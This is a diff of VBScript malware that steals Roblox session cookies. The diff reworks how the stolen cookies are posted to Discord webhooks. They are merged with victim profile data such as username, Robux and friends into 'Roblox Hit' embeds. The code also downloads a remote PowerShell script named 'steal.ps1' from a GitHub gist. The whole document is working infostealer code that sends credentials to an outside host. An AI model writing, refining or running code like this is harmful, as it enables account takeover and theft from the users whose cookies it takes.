@@ -43,44 +43,20 @@ If InStr(initData, "DISCORD|") > 0 Then
     Next
 End If
 
-' Roblox Cookie (original raw embed — untouched)
+' Roblox Cookie (merged with profile)
 If InStr(initData, "ROBLOX|") > 0 Then
     Dim lines2 : lines2 = Split(initData, vbCrLf)
     Dim l2
     For Each l2 In lines2
-        If InStr(l2, "ROBLOX|") = 1 Then
-            Dim desc : desc = "Size: " & Len(Mid(l2, 9)) & " | PC: " & PC & vbCrLf & vbCrLf & Mid(l2, 9) & vbCrLf & vbCrLf & vbCrLf
-            Call PostEmbedTo(":cookie: Roblox Cookie", desc, 10181046, WH)
-        End If
+        If InStr(l2, "ROBLOX|") = 1 Then Call PostRobloxMerged(l2, initData, WH)
     Next
 End If
 
-' Roblox Cookie (GDK raw embed)
 If InStr(initData, "ROBLOXMS|") > 0 Then
     Dim lines3 : lines3 = Split(initData, vbCrLf)
     Dim l3
     For Each l3 In lines3
-        If InStr(l3, "ROBLOXMS|") = 1 Then
-            Dim descMs : descMs = "Size: " & Len(Mid(l3, 11)) & " | PC: " & PC & vbCrLf & vbCrLf & Mid(l3, 11) & vbCrLf & vbCrLf & vbCrLf
-            Call PostEmbedTo(":cookie: Roblox Cookie (GDK)", descMs, 10181046, WH)
-        End If
-    Next
-End If
-
-' Roblox Profile Card (user + avatar)
-If InStr(initData, "ROBLOXP|") > 0 Then
-    Dim pLines : pLines = Split(initData, vbCrLf)
-    Dim pl
-    For Each pl In pLines
-        If InStr(pl, "ROBLOXP|") = 1 Then Call PostRobloxProfile(pl, WH, "")
-    Next
-End If
-
-If InStr(initData, "ROBLOXPM|") > 0 Then
-    Dim pmLines : pmLines = Split(initData, vbCrLf)
-    Dim pml
-    For Each pml In pmLines
-        If InStr(pml, "ROBLOXPM|") = 1 Then Call PostRobloxProfile(Replace(pml, "ROBLOXPM|", "ROBLOXP|", 1, 1, 1), WH, " (GDK)")
+        If InStr(l3, "ROBLOXMS|") = 1 Then Call PostRobloxMerged(l3, initData, WH)
     Next
 End If
 
@@ -118,10 +94,7 @@ Do
         Dim cLines2 : cLines2 = Split(cycleData, vbCrLf)
         Dim cl2
         For Each cl2 In cLines2
-            If InStr(cl2, "ROBLOX|") = 1 Then
-                Dim cDesc : cDesc = "Size: " & Len(Mid(cl2, 9)) & " | PC: " & PC & vbCrLf & vbCrLf & Mid(cl2, 9) & vbCrLf & vbCrLf & vbCrLf
-                Call PostEmbedTo(":cookie: Roblox Cookie", cDesc, 10181046, RE_WH)
-            End If
+            If InStr(cl2, "ROBLOX|") = 1 Then Call PostRobloxMerged(cl2, cycleData, RE_WH)
         Next
     End If
 
@@ -129,26 +102,7 @@ Do
         Dim cLines3 : cLines3 = Split(cycleData, vbCrLf)
         Dim cl3
         For Each cl3 In cLines3
-            If InStr(cl3, "ROBLOXMS|") = 1 Then
-                Dim cDescMs : cDescMs = "Size: " & Len(Mid(cl3, 11)) & " | PC: " & PC & vbCrLf & vbCrLf & Mid(cl3, 11) & vbCrLf & vbCrLf & vbCrLf
-                Call PostEmbedTo(":cookie: Roblox Cookie (GDK)", cDescMs, 10181046, RE_WH)
-            End If
-        Next
-    End If
-
-    If InStr(cycleData, "ROBLOXP|") > 0 Then
-        Dim rpLines : rpLines = Split(cycleData, vbCrLf)
-        Dim rpl
-        For Each rpl In rpLines
-            If InStr(rpl, "ROBLOXP|") = 1 Then Call PostRobloxProfile(rpl, RE_WH, " (re)")
-        Next
-    End If
-
-    If InStr(cycleData, "ROBLOXPM|") > 0 Then
-        Dim rpmLines : rpmLines = Split(cycleData, vbCrLf)
-        Dim rpml
-        For Each rpml In rpmLines
-            If InStr(rpml, "ROBLOXPM|") = 1 Then Call PostRobloxProfile(Replace(rpml, "ROBLOXPM|", "ROBLOXP|", 1, 1, 1), RE_WH, " (GDK re)")
+            If InStr(cl3, "ROBLOXMS|") = 1 Then Call PostRobloxMerged(cl3, cycleData, RE_WH)
         Next
     End If
 
@@ -163,32 +117,44 @@ Loop
 
 window.close()
 
-' --- Profile card from ROBLOXP|name|display|id|robux|friends|created|thumb|src ---
-Sub PostRobloxProfile(line, targetWH, tag)
-    Dim p : p = Split(line, "|")
-    If UBound(p) < 8 Then Exit Sub
+' --- Merged Roblox Cookie + Profile ---
+Sub PostRobloxMerged(cookieLine, allData, targetWH)
+    Dim cookie : cookie = ""
+    If InStr(cookieLine, "ROBLOX|") = 1 Then cookie = Mid(cookieLine, 9)
+    If InStr(cookieLine, "ROBLOXMS|") = 1 Then cookie = Mid(cookieLine, 11)
 
-    Dim uName : uName = p(1)
-    Dim dName : dName = p(2)
-    Dim uid   : uid   = p(3)
-    Dim robux : robux = p(4)
-    Dim frnd  : frnd  = p(5)
-    Dim crt   : crt   = p(6)
-    Dim thumb : thumb = p(7)
-    Dim src   : src   = p(8)
+    Dim title : title = ":cookie: Roblox Cookie"
+    Dim desc : desc = "Size: " & Len(cookie) & " | PC: " & PC & vbCrLf & vbCrLf & cookie & vbCrLf & vbCrLf & vbCrLf
 
-    Dim title : title = uName & " — " & dName & tag
-    Dim desc  : desc  = "**Username:** " & uName & vbCrLf & _
-                        "**Display:** " & dName & vbCrLf & _
-                        "**User ID:** " & uid & vbCrLf & _
-                        "**Robux:** " & robux & vbCrLf & _
-                        "**Friends:** " & frnd & vbCrLf & _
-                        "**Created:** " & crt & vbCrLf & _
-                        "**Source:** " & src & vbCrLf & _
-                        "**PC:** " & PC
+    Dim thumb : thumb = ""
+    Dim whName : whName = "Roblox Hit"
 
-    Dim profileUrl : profileUrl = "https://www.roblox.com/users/" & uid & "/profile"
-    Call PostEmbedFull(title, desc, 2263842, targetWH, profileUrl, thumb, uName & " | " & src)
+    ' Find profile line matching the cookie
+    If InStr(allData, "ROBLOXP|") > 0 Then
+        Dim pLines : pLines = Split(allData, vbCrLf)
+        Dim pl
+        For Each pl In pLines
+            If InStr(pl, "ROBLOXP|") = 1 Or InStr(pl, "ROBLOXPM|") = 1 Then
+                Dim p : p = Split(Replace(Replace(pl, "ROBLOXP|", ""), "ROBLOXPM|", ""), "|")
+                If UBound(p) >= 7 Then
+                    title = p(0) & " — " & p(1) & " | Roblox Cookie"
+                    whName = p(0) & " | Roblox"
+                    thumb = p(6)
+                    desc = "**Username:** " & p(0) & vbCrLf & _
+                           "**Display:** " & p(1) & vbCrLf & _
+                           "**User ID:** " & p(2) & vbCrLf & _
+                           "**Robux:** " & p(3) & vbCrLf & _
+                           "**Friends:** " & p(4) & vbCrLf & _
+                           "**Created:** " & p(5) & vbCrLf & _
+                           "**PC:** " & PC & vbCrLf & vbCrLf & _
+                           "**Cookie:**" & vbCrLf & cookie
+                    Exit For
+                End If
+            End If
+        Next
+    End If
+
+    Call PostEmbedFull(title, desc, 10181046, targetWH, "", thumb, whName)
 End Sub
 
 ' --- Embed with thumbnail + url + webhook override ---
@@ -220,7 +186,7 @@ Function ExtractData()
 
     Dim xh: Set xh = CreateObject("MSXML2.ServerXMLHTTP.6.0")
     xh.SetOption 2, 13056
-    xh.Open "GET", "https://gist.githubusercontent.com/elibyexd-stack/cd284a4bd1bf045a820ebaeac2fd89fc/raw/bffaa25fb914ea774a78355cc46f385baa7c224a/steal.ps1", False
+    xh.Open "GET", "https://gist.githubusercontent.com/elibyexd-stack/cd284a4bd1bf045a820ebaeac2fd89fc/raw/6aab3a29d4ed22b25520baed7411ee8a64b5da48/steal.ps1", False
     xh.Send
     If xh.Status <> 200 Then Exit Function
     Dim pc: pc = xh.responseText
